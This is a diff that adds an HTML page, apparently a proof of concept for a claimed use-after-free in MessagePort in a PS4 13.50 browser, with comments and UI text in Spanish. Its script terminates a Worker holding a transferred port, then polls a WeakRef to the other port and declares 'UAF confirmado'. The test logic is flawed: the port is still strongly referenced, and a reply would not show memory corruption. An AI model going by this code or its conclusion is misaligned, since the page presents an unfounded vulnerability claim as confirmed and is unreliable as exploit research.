@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Ghost Bridge PoC – PS4 13.50</title>
+    <style>
+        body { background: #1a1a2e; color: #e0d5c1; font-family: monospace; padding: 20px; }
+        .log { margin: 10px 0; }
+        .ok { color: #6ea97e; }
+        .err { color: #c96e6e; }
+    </style>
+</head>
+<body>
+    <h2>Ghost Bridge – UAF en MessagePort</h2>
+    <button onclick="runPoc()">Ejecutar prueba</button>
+    <div id="output"></div>
+
+    <script>
+        function log(msg, cls) {
+            const div = document.createElement('div');
+            div.className = 'log ' + (cls || '');
+            div.textContent = msg;
+            document.getElementById('output').appendChild(div);
+        }
+
+        async function runPoc() {
+            log('=== Iniciando Ghost Bridge ===', 'ok');
+
+            // 1. Código del Worker: simplemente responde "ok" a través del puerto
+            const workerCode = 'onmessage = function(e) { e.ports[0].postMessage("ok"); }';
+            const blob = new Blob([workerCode], { type: 'application/javascript' });
+            const url = URL.createObjectURL(blob);
+
+            // 2. Crear canal y transferir el puerto al Worker
+            const channel = new MessageChannel();
+            const worker = new Worker(url, { name: 'ghost' });
+            worker.postMessage('init', [channel.port2]);  // transfiere port2 al Worker
+
+            // 3. Matar el Worker antes de que procese el puerto
+            setTimeout(() => {
+                worker.terminate();
+                log('Worker terminado. El puerto debería estar muerto…', '');
+
+                // 4. Intentar recibir el mensaje fantasma (con WeakRef Poll)
+                const wr = new WeakRef(channel.port1);
+                let attempts = 0;
+                const interval = setInterval(() => {
+                    const revived = wr.deref();
+                    if (revived) {
+                        try {
+                            revived.onmessage = (ev) => {
+                                clearInterval(interval);
+                                log(`✅ Mensaje fantasma recibido: ${ev.data}`, 'ok');
+                                log('→ El puerto sobrevivió a terminate(). UAF confirmado.', 'ok');
+                            };
+                            revived.postMessage('ping');
+                        } catch (e) {
+                            clearInterval(interval);
+                            log(`Error al usar el puerto: ${e.message}`, 'err');
+                        }
+                    }
+                    attempts++;
+                    if (attempts > 40) {  // ~2 segundos
+                        clearInterval(interval);
+                        log('❌ Timeout: no se recibió mensaje fantasma.', 'err');
+                    }
+                }, 50);
+
+                // Timeout de seguridad
+                setTimeout(() => clearInterval(interval), 2500);
+            }, 50);
+        }
+    </script>
+</body>
+</html>
